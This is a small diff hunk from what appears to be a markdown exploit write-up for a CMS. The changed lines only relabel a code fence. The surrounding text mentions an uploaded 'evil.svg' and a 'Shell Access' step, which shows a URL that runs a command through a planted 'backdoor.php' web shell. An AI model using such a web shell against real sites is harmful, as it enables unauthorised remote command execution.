@@ -46,7 +46,7 @@ SVG lands at: `http://target/img/cms/evil.svg`
 
 ### Step 3: Shell Access
 
-```
+```text
 http://target/themes/{theme-name}/backdoor.php?cmd=id
 ```
 
